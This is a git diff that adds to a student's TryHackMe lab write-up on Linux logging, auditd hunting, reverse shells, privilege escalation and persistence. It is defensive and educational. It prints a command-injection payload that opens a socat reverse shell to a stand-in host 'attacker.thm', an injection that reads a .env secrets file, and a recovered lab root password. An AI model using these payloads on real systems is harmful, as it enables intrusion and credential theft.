@@ -1,5 +1,7 @@
 **### LINUX LOGGING**
 
+**### LINUX LOGGING**
+
  Linux distributions include the likes Debian, Ubuntu, CentOS, or RHEL. U nlike window thta require specialtools like event veiwerr to log events, Linux log events in plain text file and store those evnt in the  /var/log folder.
 
 For the sake of thise projcet i will using the vm and log  attached to TRYHACKME room for this project.
@@ -398,4 +400,150 @@ For this task, i make use pof the ausearch commnd and grep command to search for
 
 <img width="495" height="376" alt="DOTA3 cryptominer task 2" src="https://github.com/user-attachments/assets/b75ec37d-3af7-4b3a-99e6-f497a1a44d48" />
 
+**TASK 3: Which IP address range did the attacker scan for an exposed SSH?
+Answer Example: 10.0.0.1-10.0.0.126.**
+
+For this task i make use of the command **_sudo grep -En "10.10" /home/ubuntu/scenario/* 2>/dev/null || true_** which search for Ip address of that range in the directories which reveal the ip range  as **_10.10.12.1-10.10.12.10_** as shown in the screenshot below:
+
+<img width="478" height="214" alt="DOTA3 cryptominer task 3" src="https://github.com/user-attachments/assets/67ff57fb-a29e-424b-8d3a-a2879265e9bc" />
+
+**### REVERSE SHELL**
+
+For every initial access, threat actors face  challenge like Buggy command output, execution delays and timeouts, rate limits, network restrictions. to address this hinderances, the threat actor  establish **a reverse shell** - a session from the victim to the attacker, a more convenient and often the only possible action to continue the attack. i have tabulate below the thre main method of opening reverse shell  on linux.
+
+<img width="485" height="232" alt="Reverse shell " src="https://github.com/user-attachments/assets/3a7d0292-bc3e-44da-a68b-edddd467bc0d" />
+
+**### PRACTICALS**
+In this task, use the VM to see how TryPingMe vulnerability works in practice:
+    - Access TryPingMe through your browser or AttackBox at http://10.48.132.196:8000
+    - Access the scenario auditd logs at ausearch -i -if /home/ubuntu/scenario/audit.log
+
+**TASK 1: Run 127.0.0.1 && whoami in the TryPingMe web app.
+What output do you see after the ping results?**
+
+For this task , i open trypingme app through the firefox on  **_http://10.48.132.196:8000_** then enter the commnd to ping the IP address 127.0.0.1 and then reveal the user of the system which reveal the output to be to be **_svctrypingme_** as shown in the screenshot below:
+
+<img width="475" height="416" alt="Reverse shell  task 1" src="https://github.com/user-attachments/assets/3e477e2a-69fc-49ee-a26d-9230f93bcbb7" />
+
+**TASK 2: Now try spawning a reverse shell to the imaginary "attacker.thm" address.
+Run 127.0.0.1 && socat TCP:attacker.thm:1337 EXEC:sh in the web app.
+What is the flag returned in the TryPingMe response?**
+
+For this task i input the command  **_127.0.0.1 && socat TCP:attacker.thm:1337 EXEC:sh_**  on the web application which reveal the flag to be **_THM{revshells_practitioner!}_** as shown in the screenshot below:
+
+<img width="453" height="380" alt="Reverse shell  task 2" src="https://github.com/user-attachments/assets/4f716d76-85c4-44ec-bb2e-1d93b8dd7f03" />
+
+**TASK 3: Now look at the exported auditd logs at /home/ubuntu/scenario.
+Which IP spawned a similar reverse shell via the TryPingMe app?**
+
+For this task, i read the audit log of the  directory with the command **_cat /home/ubuntu/scenario/audit.log_**  i scrolled down the log to realised the only IP address present in the log to be **_10.14.105.255_** as shown in th screenshot below:
+
+<img width="959" height="362" alt="Reverse shell  task 3" src="https://github.com/user-attachments/assets/45a0e1dd-a007-4f3a-8ad5-699356371dfe" />
+
+Initial access doesnt really designate that the system is fully compromised, because the compromised user migjt be of low level access tpo sensitive information . so in this case attacker require priveledge esclation.in order to achivce this the attacker need to get the root user through one of the command tabulated below:
+
+<img width="469" height="204" alt="Reverse shell P escalation" src="https://github.com/user-attachments/assets/0bea16f7-fcf2-4dc0-8096-da1be676afa8" />
+
+
+Detecting  priveldege escalation might be difficult becuse theie are many SUID(Set owner user ID) on executio misconfiguration and software  vulnerbilities. It is always better to look into surrounding events as well. 
+
+**### PRACTICAL**
+Continue with the TryPingMe scenario and find out what followed the reverse shell!
+You can start the hunt from  /home/ubuntu/scenario/audit.log.
+
+**TASK 1: Which command line was used to look for the "pass" keyword in files?**
+
+For this task i made use of the ausearch command and pipe it to search for the word pass  with the command **_ausearch -i -if /home/ubuntu/scenario/audit.log_** which reveal the command  line in argc a0 =-grep,  a1 = iR, a2 = pass.  and the command is **grep -iR pass** as shown in nthe screenshot  below:
+
+<img width="476" height="133" alt="Reverse shell P escalation task 1" src="https://github.com/user-attachments/assets/19bab732-6d84-4aab-abdb-b18ff38d152b" />
+
+**TASK 2: Which command line was used to escalate privileges to root?**
+
+For this task,i made use of the ausearch command again but pipe it to search for root with the command **_ausearch -i -if /home/ubuntu/scenario/audit.log |  grep root_**  whicj reaveal the command to be **_su root_** as shown in the screenshot below:
+
+<img width="476" height="245" alt="Reverse shell P escalation task 2" src="https://github.com/user-attachments/assets/28ef445d-5e61-4ff6-82e9-531fb976f70f" />
+
+**TASK 3 : Looking at the detected .env file, what was the root password?**
+For this task, i make use of tyhe same auseatrch comand to searh for .env file   with **_ausearch -i -if /home/ubuntu/scenario/audit.log | grep .env_**. This reveal the command to be **_cat .env.local_** as shown in the screenshot below:
+
+<img width="473" height="141" alt="Reverse shell P escalation task 3a" src="https://github.com/user-attachments/assets/144ebff0-3b31-406f-a27d-bf2dea293971" />
+I  then took this command to trypingme a**_s  127.0.0.1 && cat .env.local_** where the password was reveal as **_nGql1pQkGa_** shown in the screenshot below
+
+<img width="463" height="385" alt="Reverse shell P escalation task 3b" src="https://github.com/user-attachments/assets/60f11dd8-07bf-46f6-aa08-fd93f6d35de2" />
+
+**### Threat Actor persistence on Linux**
+Linux servers can run for years without a single reboot and are often left untouched unless something breaks. Some threat actors rely on it and do not rush to establish [Persistence](https://attack.mitre.org/tactics/TA0003/). However, those aiming for long-term access often set up one or two additional backdoors.
+1. **Cron Persistence 
+2. systemd Persistence**
+
+**CRON PERSISTENCE:**Cron jobs are like scheduled tasks in Windows - they  run a process on schedule and the most popular persistence method. where a threat actore add a new line to the  victim cron job file.
+
+**SYSTEMD PERSISTENCE**Systemd services host the most critical system components. Nowadays, DNS, SSH, and nearly every web service are organized as separate .service files located at /lib/systemd/system or /etc/systemd/system folders. With "root" privileges, you can make your own services, as can the threat actors. 
+
+I have tabulated  below some method of detceting Persistenc both in crons and systemd
+
+<img width="469" height="194" alt="Reverse shell P persistence" src="https://github.com/user-attachments/assets/bd8c0c65-98b0-4ef6-9535-001d03e9f475" />
+
+**### PRACTICALS**
+
+In th**is task, try to detect two persistence methods by using auditd logs.
+Once detected, launch the persisted malware (e.g. /bin/malware) and get your flag!**
+
+**TASK 1:What flag did you get after running the malware persisting as a service?**
+
+For this task, my first step is to search for the file that contin the file,  subce we kniw systemd persistence  is always located in the /etc/systemd directory. I  made use of the command _**ausearch -i -f /etc/systemd**_ which reveal the path to the location of the executable malware as **_/etc/systemd/system/tux.service_** as shwon in the screenshot below.
+
+<img width="530" height="335" alt="Reverse shell P persistence tsk 1" src="https://github.com/user-attachments/assets/f1a01eba-17b3-495d-8231-02c9686c9877" />
+
+The next step is to read  the file with **_cat /etc/systemd/system/tux.service_**  which reveal the executable malware path  to be **_/var/lib/misc/tux_** as shown in the screenshot below:
+
+<img width="479" height="110" alt="Reverse shell P persistence tsk 1B" src="https://github.com/user-attachments/assets/819158ea-20f7-472e-a22d-12c81c9d6561" />
+
+To reveal the flag, since i know the flag will alway start with THM insted of read the whole file using the cat command i make use of the grep command to search for THM  with the command **_grep -a THM /var/lib/misc/tux_**  which reveal the flag to be **_THM{hidden_penguin!}_** as shown in the screenshot below:|
+
+<img width="476" height="100" alt="Reverse shell P persistence tsk 1c" src="https://github.com/user-attachments/assets/c039301d-ff68-4bdd-9a4e-8b7b4ab36582" />
+
+**TASK 2: What flag did you get after running the malware persisting as a cron job?**
+
+In this task i make use of the command **_ausearch -i -x cron_**  tpo look for the path to the file which reveal the path to be
+**_/var/spool/cron_**   a shown in the screenshot below:
+
+<img width="486" height="269" alt="Reverse shell P persistence tsk 2a" src="https://github.com/user-attachments/assets/cf21c18d-84d8-49fd-a1f9-e9cd9c4dff11" />
+
+I then use the ls (**_ls /var/spool/cron_**)command to list the file which reveal the **crontabs**
+
+i then use the sudo ls (**_sudo ls /var/spool/cron/crontabs_**) which reveal the **roots** as shown in the screenshot below:
+
+<img width="482" height="101" alt="Reverse shell P persistence tsk 2b" src="https://github.com/user-attachments/assets/7b7a886a-322f-4c94-a9b7-260772d31551" />
+
+After this i use admin access to read the root file with **_(sudo cat /var/spool/cron/crontabs/root)_** which reval the path to be **_usr/sbin/phoenix_**  as shown below:
+
+<img width="485" height="273" alt="Reverse shell P persistence tsk 2c" src="https://github.com/user-attachments/assets/386d14f3-c628-4072-8d18-2843a1f3832f" />
+
+To get the  flag i runa the _**usr/sbin/phoenix**_ and input the path  when requested to be **/var/spool/cron/crontabs/root** and the flag wa revealed to be **THM{ressurect_on_reboot!}** as shown in the screenshot below:
+
+<img width="477" height="98" alt="Reverse shell P persistence tsk 2d" src="https://github.com/user-attachments/assets/cfa3e026-44bd-46ea-a711-08d4f78d29f3" />
+
+Task above  talk about how the attacker can escape reboot duri g initial access, how about if attacker want to return to its victim server without droping malware. This al depend on how the attacker break in, in the first place.
+
+IF SSH is exposed, attacker can break in, create new user and add it i to the priviledge group the use it for Persistence logging, this can be tracked by **_cat /var/log/auth.log | grep -E 'useradd|usermod_**'  and usearch for  for the process id.
+
+Another mean of persistence is to Backdoor the  SSH key of ojne of the user   and use then for future logging insted of password.This technique is difficult for IT to spot as malicious keys can blend in with legitimate ones .Authorisatiob key are store in the ~/.ssh/authorized_keys. The bet way to investigate this is to  monitor changes to these files using auditd _**(ausearch -i -f /.ssh/authorized_keys)**_
+
+**Application Persistence:**: Threat actor can make used of breach admin accaount of a worlpreess website, attacke will use that accaount to run a command through the backdoor. - no cron jobs or SSH keys required! Moreover, because the persistence lives in the application layer, auditd and system logs often never see it.
+
+**### ACCOUNT PERSISTENCE PRACTICAL TASK**
+
+**Now, detect two more persistence methods on the VM: Backdoored user and SSH key.
+You can use auditd (ausearch -i) and authentication logs to answer the questions.**
+
+**TASK 1:  Which user was created and added to the sudo group?**
+
+For this task, since i  make use of the  command to read the auth.log where sh auntentication log ws store with the command **_cat /var/log/auth.log | grep -E 'useradd|usermod'_** which reveal the user added to priviledge group to be **_koichi_** as shown in the screenshot below:
+
+<img width="466" height="80" alt="app persistenc task 1" src="https://github.com/user-attachments/assets/99ea152f-41bb-4d69-8486-cd48b7b95f6d" />
+
+**TASK 2: Which file was changed to allow SSH key persistence?**
+
+For this task, i made use of the auditd command **_ausearch -i -if /.ssh/authorized_keys_** which reveal the file path to be **_/root/.ssh/authorized_keys_**
 
